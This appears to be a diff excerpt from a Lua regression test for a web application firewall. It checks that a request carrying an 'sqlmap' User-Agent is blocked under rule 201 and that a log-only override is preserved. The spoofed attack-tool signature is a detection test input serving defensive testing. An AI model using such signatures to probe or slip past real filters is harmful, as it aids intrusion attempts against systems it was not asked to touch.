-
--- ── Regression: BAD_UA score=99 hard-blocks, explicit logonly stays audit ──
-do
-  disable_all_rules()
-  waf.set_rule("rule_bad_ua", "challenge")
-
-  local hit, reason, ttl, action, hits, rule_id = waf.check(fresh_ctx({
-    headers = { ["User-Agent"] = "sqlmap/1.5.0" },
-  }))
-  check(hit == true,                                "bad_ua score99 — hit=true")
-  check(reason == "WAF_BAD_UA:UA_SQLMAP:score=99", "bad_ua score99 — exact reason")
-  check(action == "block",                         "bad_ua score99 — action=block")
-  check(ttl == waf.get_config().block_ttl_sec,      "bad_ua score99 — block ttl")
-  check(rule_id == 201,                             "bad_ua score99 — rule id 201")
-  check(hits and hits[1] and hits[1].action == "block", "bad_ua score99 — hits entry block")
-
-  disable_all_rules()
-  waf.set_rule("rule_bad_ua", "logonly")
-  local hit2, _r2, _t2, action2 = waf.check(fresh_ctx({
-    headers = { ["User-Agent"] = "sqlmap/1.5.0" },
-  }))
-  check(hit2 == true,          "bad_ua score99 logonly — hit=true")
-  check(action2 == "logonly",  "bad_ua score99 logonly — override preserved")
 end
 
 if fails > 0 then
